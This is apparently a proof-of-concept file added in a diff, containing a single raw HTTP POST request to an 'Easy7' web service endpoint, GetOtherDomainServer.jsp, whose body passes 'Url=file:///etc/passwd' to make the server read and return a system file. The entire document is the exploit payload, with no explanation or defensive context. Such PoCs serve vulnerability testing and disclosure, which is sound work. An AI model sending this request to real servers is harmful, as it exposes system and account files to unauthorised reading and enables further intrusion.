@@ -1,0 +1,9 @@
+POST /Easy7/apps/WebService/GetOtherDomainServer.jsp HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 22
+User-Agent: Mozilla/5.0 (Windows NT 5.1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/34.0.1866.237 Safari/537.36
+Connection: close
+Accept-Encoding: gzip
+
+Url=file:///etc/passwd
